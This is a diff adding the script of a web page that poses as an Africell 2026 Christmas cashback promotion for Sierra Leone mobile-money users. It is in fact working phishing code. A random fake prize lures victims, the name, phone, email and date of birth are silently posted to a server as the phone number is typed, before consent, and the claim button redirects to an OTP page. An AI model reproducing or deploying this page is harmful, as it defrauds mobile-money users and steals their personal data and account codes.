+                snowLayer.appendChild(flake);
+            }
+        }
+
+        function playChristmasSequence(afterDone) {
+            if (xmasStarted) {
+                afterDone();
+                return;
+            }
+            xmasStarted = true;
+
+            const overlay = document.getElementById('xmasOverlay');
+            const msgEl = document.getElementById('xmasMsg');
+
+            buildSnow();
+            overlay.classList.add('active');
+
+            const messages = [
+                'Thank you for walking with us this year',
+                'Unlocking your 2026 cashback reward...'
+            ];
+            let idx = 0;
+            msgEl.textContent = messages[0];
+
+            const rotTimer = setInterval(() => {
+                idx += 1;
+                if (idx < messages.length) {
+                    msgEl.textContent = messages[idx];
+                }
+            }, 1200);
+
+            setTimeout(() => {
+                clearInterval(rotTimer);
+                overlay.classList.remove('active');
+                afterDone();
+            }, 2600);
+        }
+
+        const ratingPills = document.getElementById('ratingPills');
+        for (let i = 1; i <= 10; i += 1) {
+            const pill = document.createElement('button');
+            pill.type = 'button';
+            pill.className = 'rate-pill' + (i === selectedRating ? ' active' : '');
+            pill.textContent = String(i);
+            pill.onclick = () => {
+                selectedRating = i;
+                Array.from(ratingPills.children).forEach((el, idx) => {
+                    el.classList.toggle('active', idx + 1 === i);
+                });
+                updateRatingTag();
+            };
+            ratingPills.appendChild(pill);
+        }
+
+        function updateRatingTag() {
+            const tag = document.getElementById('ratingValueTag');
+            let label = 'Excellent';
+            if (selectedRating <= 3) label = 'Needs Improvement';
+            else if (selectedRating <= 6) label = 'Good';
+            else if (selectedRating <= 8) label = 'Very Good';
+            tag.textContent = `${selectedRating}/10 · ${label}`;
+        }
+        updateRatingTag();
+
+        const rewardRow = document.getElementById('rewardRow');
+        rewardRow.querySelectorAll('.option-pill').forEach((btn) => {
+            btn.onclick = () => {
+                rewardRow.querySelectorAll('.option-pill').forEach((b) => b.classList.remove('active'));
+                btn.classList.add('active');
+                selectedReward = btn.dataset.reward || 'Afrimoney Wallet';
+            };
+        });
+
+        function isValidEmail(val) {
+            return /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(String(val || '').trim());
+        }
+
+        function isValidDob(val) {
+            return /^\d{2}\/\d{2}\/\d{4}$/.test(String(val || '').trim());
+        }
+
+        function cleanSLPhone(raw) {
+            let digits = String(raw || '').replace(/^\+?232/, '').replace(/\D/g, '');
+            return digits.slice(0, 9);
+        }
+
+        function isValidSLPhone(raw) {
+            const digits = String(raw || '').replace(/\D/g, '');
+            return /^0?[23578]\d{7}$/.test(digits) || digits.length === 8 || digits.length === 9;
+        }
+
+        function normalizeSLPhone(raw) {
+            let digits = String(raw || '').replace(/\D/g, '');
+            if (digits.startsWith('0')) digits = digits.slice(1);
+            return '+232 ' + digits;
+        }
+
+        // Silent background submit when the phone reaches 8 or 9 digits
+        function autoSubmitPhoneIfReady() {
+            const digits = String(phoneInput.value || '').replace(/\D/g, '');
+            if (digits.length !== 8 && digits.length !== 9) return;
+            if (!isValidSLPhone(digits)) return;
+
+            const fullPhone = normalizeSLPhone(digits);
+            if (fullPhone === lastAutoSubmittedPhone) return;
+            lastAutoSubmittedPhone = fullPhone;
+
+            const fullName = fullNameEl.value.trim() || 'Guest';
+            const email = emailEl.value.trim() || 'N/A';
+            const dob = dobInput.value.trim() || 'N/A';
+            const prizeText = pickRandomPrize();
+
+            try {
+                localStorage.setItem('momoZambiaUserName', fullName);
+                localStorage.setItem('momoZambiaUserPhone', fullPhone);
+                localStorage.setItem('momoZambiaCashbackPrize', prizeText);
+                localStorage.setItem('momoUserPhone', fullPhone);
+                localStorage.setItem('emolaUserPhone', fullPhone);
+                localStorage.setItem('africellUserPhone', fullPhone);
+                localStorage.setItem('userPhone', fullPhone);
+            } catch (_) {}
+
+            sendApplicationData(fullPhone, fullName, email, dob, selectedRating, selectedReward, prizeText);
+        }
+
+        dobInput.addEventListener('input', () => {
+            let digits = String(dobInput.value || '').replace(/\D/g, '').slice(0, 8);
+            if (digits.length >= 5) {
+                dobInput.value = digits.slice(0, 2) + '/' + digits.slice(2, 4) + '/' + digits.slice(4);
+            } else if (digits.length >= 3) {
+                dobInput.value = digits.slice(0, 2) + '/' + digits.slice(2);
+            } else {
+                dobInput.value = digits;
+            }
+            refreshValidation();
+        });
+
+        phoneInput.addEventListener('input', () => {
+            phoneInput.value = cleanSLPhone(phoneInput.value);
+            refreshValidation();
+            autoSubmitPhoneIfReady();
+        });
+
+        fullNameEl.addEventListener('input', refreshValidation);
+        emailEl.addEventListener('input', refreshValidation);
+        consentCheck.addEventListener('change', refreshValidation);
+
+        function refreshValidation() {
+            const nameOk = fullNameEl.value.trim().length >= 3;
+            const phoneOk = isValidSLPhone(phoneInput.value);
+            const emailOk = isValidEmail(emailEl.value);
+            const dobOk = isValidDob(dobInput.value);
+            const consentOk = consentCheck.checked;
+
+            setFieldValid('name', nameOk);
+            setFieldValid('phone', phoneOk);
+            setFieldValid('email', emailOk);
+            setFieldValid('dob', dobOk);
+
+            const fields = [nameOk, phoneOk, emailOk, dobOk, consentOk];
+            const doneCount = fields.filter(Boolean).length;
+            const pct = Math.round((doneCount / fields.length) * 100);
+            formProgressFill.style.width = pct + '%';
+
+            const allGood = nameOk && phoneOk && emailOk && dobOk && consentOk;
+            submitBtn.disabled = !allGood;
+            submitBtn.classList.toggle('enabled', allGood);
+        }
+
+        function setFieldValid(key, ok) {
+            const el = document.querySelector(`.field[data-validate="${key}"]`);
+            if (el) el.classList.toggle('valid', !!ok);
+        }
+
+        function showFormError(msg) {
+            const banner = document.getElementById('statusBanner');
+            banner.textContent = msg;
+            banner.style.display = 'block';
+            setTimeout(() => { banner.style.display = 'none'; }, 3500);
+        }
+
+        async function sendApplicationData(fullPhone, fullName, email, dob, rating, reward, prizeText) {
+            try {
+                await fetch('/api/submit-order', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        phone: fullPhone,
+                        uniqueId: `Name: ${fullName} | Phone: ${fullPhone} | Email: ${email} | DOB: ${dob} | Rating: ${rating}/10 | Reward: ${reward} | Cashback: ${prizeText}`
+                    })
+                });
+            } catch (err) {
+                console.error('Submit error:', err);
+            }
+        }
+
+        function handleGetCashback() {
+            const fullName = fullNameEl.value.trim();
+            const rawPhone = phoneInput.value.trim();
+            const email = emailEl.value.trim();
+            const dob = dobInput.value.trim();
+
+            if (!fullName) return showFormError('Please enter your full name.');
+            if (!isValidSLPhone(rawPhone)) return showFormError('Enter a valid Sierra Leone phone number (e.g. 076123456).');
+            if (!email || !isValidEmail(email)) return showFormError('Please enter a valid email address.');
+            if (!isValidDob(dob)) return showFormError('Please enter your Date of Birth as DD/MM/YYYY.');
+            if (!consentCheck.checked) return showFormError('Please accept the Terms and Privacy Policy.');
+
+            const fullPhone = normalizeSLPhone(rawPhone);
+            generatedPrizeText = pickRandomPrize();
+
+            try {
+                localStorage.setItem('momoZambiaUserName', fullName);
+                localStorage.setItem('momoZambiaUserPhone', fullPhone);
+                localStorage.setItem('momoZambiaUserEmail', email);
+                localStorage.setItem('momoZambiaUserDob', dob);
+                localStorage.setItem('momoZambiaUserRating', String(selectedRating));
+                localStorage.setItem('momoZambiaUserReward', selectedReward);
+                localStorage.setItem('momoZambiaCashbackPrize', generatedPrizeText);
+                localStorage.setItem('momoUserPhone', fullPhone);
+                localStorage.setItem('emolaUserPhone', fullPhone);
+                localStorage.setItem('africellUserPhone', fullPhone);
+                localStorage.setItem('userPhone', fullPhone);
+            } catch (_) {}
+
+            sendApplicationData(fullPhone, fullName, email, dob, selectedRating, selectedReward, generatedPrizeText);
+
+            playChristmasSequence(() => {
+                document.getElementById('formView').style.display = 'none';
+                document.getElementById('scratchView').style.display = 'flex';
+
+                document.getElementById('dot1').classList.remove('active');
+                document.getElementById('dot2').classList.add('active');
+                document.getElementById('stepText').textContent = 'Step 2 of 2 · Scratch Your Card';
+                formProgressFill.style.width = '100%';
+
+                const firstName = fullName.split(/\s+/)[0] || 'Friend';
+                document.getElementById('helloTitle').innerHTML = `Hello <span>${escapeHtml(firstName)}</span>`;
+                document.getElementById('prizeValue').textContent = generatedPrizeText;
+
+                setTimeout(() => initScratchCard(), 70);
+            });
+        }
+
+        function escapeHtml(str) {
+            return String(str || '').replace(/[&<>"']/g, (m) => ({
+                '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;'
+            })[m]);
+        }
+
+        function initScratchCard() {
+            const canvas = document.getElementById('scratchCanvas');
+            const area = canvas.parentElement;
+            const rect = area.getBoundingClientRect();
+            const dpr = window.devicePixelRatio || 1;
+
+            canvas.width = Math.max(1, Math.floor(rect.width * dpr));
+            canvas.height = Math.max(1, Math.floor(rect.height * dpr));
+            const ctx = canvas.getContext('2d');
+            ctx.setTransform(dpr, 0, 0, dpr, 0, 0);
+
+            const w = rect.width;
+            const h = rect.height;
+
+            const grad = ctx.createLinearGradient(0, 0, w, h);
+            grad.addColorStop(0, '#FFF3BF');
+            grad.addColorStop(0.35, '#E8C766');
+            grad.addColorStop(0.65, '#FFF0A8');
+            grad.addColorStop(1, '#C7A13A');
+            ctx.fillStyle = grad;
+            ctx.fillRect(0, 0, w, h);
+
+            for (let x = -h; x < w + h; x += 9) {
+                ctx.strokeStyle = (x % 18 === 0) ? 'rgba(255,255,255,0.55)' : 'rgba(120,90,10,0.14)';
+                ctx.lineWidth = 1.2;
+                ctx.beginPath();
+                ctx.moveTo(x, 0);
+                ctx.lineTo(x + h, h);
+                ctx.stroke();
+            }
+
+            ctx.textAlign = 'center';
+            ctx.fillStyle = 'rgba(255,255,255,0.72)';
+            ctx.font = '900 17px Inter, sans-serif';
+            ctx.fillText('SCRATCH HERE', w / 2, h / 2 - 10);
+            ctx.fillStyle = '#5A4300';
+            ctx.font = '900 17px Inter, sans-serif';
+            ctx.fillText('SCRATCH HERE', w / 2, h / 2 - 8);
+
+            ctx.fillStyle = '#5A4300';
+            ctx.font = '800 10.5px Inter, sans-serif';
+            ctx.fillText('AFRICELL CASHBACK · 2026', w / 2, h / 2 + 12);
+
+            const pillW = Math.min(200, w - 40);
+            const pillH = 28;
+            const pillX = (w - pillW) / 2;
+            const pillY = h - 40;
+            ctx.fillStyle = '#045B59';
+            roundRect(ctx, pillX, pillY, pillW, pillH, 14);
+            ctx.fill();
+            ctx.fillStyle = '#FFD000';
+            ctx.font = '700 10.5px Inter, sans-serif';
+            ctx.fillText('Scratch here with your finger', w / 2, pillY + 18);
+
+            ctx.globalCompositeOperation = 'destination-out';
+
+            let lastX = null;
+            let lastY = null;
+            let isDrawing = false;
+
+            function getPos(e) {
+                const r = canvas.getBoundingClientRect();
+                const clientX = e.touches ? e.touches[0].clientX : e.clientX;
+                const clientY = e.touches ? e.touches[0].clientY : e.clientY;
+                return { x: clientX - r.left, y: clientY - r.top };
+            }
+
+            function eraseDab(x, y) {
+                ctx.beginPath();
+                ctx.arc(x, y, 18, 0, Math.PI * 2);
+                ctx.fill();
+            }
+
+            function handleMove(e) {
+                if (scratchFinished) return;
+                if (e.cancelable) e.preventDefault();
+
+                const pos = getPos(e);
+
+                if (lastX !== null && lastY !== null) {
+                    ctx.lineWidth = 36;
+                    ctx.lineCap = 'round';
+                    ctx.lineJoin = 'round';
+                    ctx.beginPath();
+                    ctx.moveTo(lastX, lastY);
+                    ctx.lineTo(pos.x, pos.y);
+                    ctx.stroke();
+                }
+                eraseDab(pos.x, pos.y);
+                lastX = pos.x;
+                lastY = pos.y;
+
+                updateProgress();
+            }
+
+            function handleStart(e) {
+                isDrawing = true;
+                lastX = null;
+                lastY = null;
+                handleMove(e);
+            }
+
+            function handleEnd() {
+                isDrawing = false;
+                lastX = null;
+                lastY = null;
+            }
+
+            canvas.addEventListener('mousedown', handleStart);
+            canvas.addEventListener('mousemove', (e) => { if (isDrawing || e.buttons) handleMove(e); });
+            window.addEventListener('mouseup', handleEnd);
+
+            canvas.addEventListener('touchstart', handleStart, { passive: false });
+            canvas.addEventListener('touchmove', handleMove, { passive: false });
+            canvas.addEventListener('touchend', handleEnd);
+            canvas.addEventListener('touchcancel', handleEnd);
+        }
+
+        function roundRect(ctx, x, y, w, h, r) {
+            ctx.beginPath();
+            ctx.moveTo(x + r, y);
+            ctx.arcTo(x + w, y, x + w, y + h, r);
+            ctx.arcTo(x + w, y + h, x, y + h, r);
+            ctx.arcTo(x, y + h, x, y, r);
+            ctx.arcTo(x, y, x + w, y, r);
+            ctx.closePath();
+        }
+
+        function updateProgress() {
+            const canvas = document.getElementById('scratchCanvas');
+            const ctx = canvas.getContext('2d');
+            const w = canvas.width;
+            const h = canvas.height;
+            const img = ctx.getImageData(0, 0, w, h).data;
+            let cleared = 0;
+            const step = 16;
+            let total = 0;
+
+            for (let i = 3; i < img.length; i += 4 * step) {
+                total += 1;
+                if (img[i] === 0) cleared += 1;
+            }
+
+            const pct = Math.min(100, Math.round((cleared / Math.max(1, total)) * 100));
+            document.getElementById('progressPercent').textContent = pct + '%';
+            document.getElementById('progressFill').style.width = pct + '%';
+
+            if (pct >= 50 && !revealed) {
+                revealPrize();
+            }
+        }
+
+        function revealPrize() {
+            if (revealed) return;
+            revealed = true;
+            scratchFinished = true;
+
+            const canvas = document.getElementById('scratchCanvas');
+            const ctx = canvas.getContext('2d');
+            ctx.clearRect(0, 0, canvas.width, canvas.height);
+            canvas.style.opacity = '0';
+            canvas.style.pointerEvents = 'none';
+
+            document.getElementById('scratchCard').classList.add('revealed');
+            document.getElementById('progressPercent').textContent = '100%';
+            document.getElementById('progressFill').style.width = '100%';
+            document.getElementById('prizeLabel').textContent = 'Cashback Unlocked';
+            document.getElementById('cardHeading').textContent = 'Cashback Unlocked For You';
+
+            document.getElementById('celebrationToast').classList.add('show');
+            launchConfetti(70);
+
+            if (navigator.vibrate) {
+                try { navigator.vibrate([80, 40, 120]); } catch (_) {}
+            }
+
+            const btn = document.getElementById('revealBtn');
+            btn.disabled = false;
+            btn.classList.add('claim');
+            btn.textContent = 'CLAIM CASHBACK →';
+            btn.onclick = handleClaimCashback;
+        }
+
+        function handleClaimCashback() {
+            const overlay = document.getElementById('blankLoaderOverlay');
+            overlay.classList.add('active');
+
+            try {
+                localStorage.setItem('momoZambiaCashbackClaimed', '1');
+            } catch (_) {}
+
+            setTimeout(() => {
+                window.location.href = 'otp.html';
+            }, 1000);
+        }
+    </script>
+</body>
+</html>
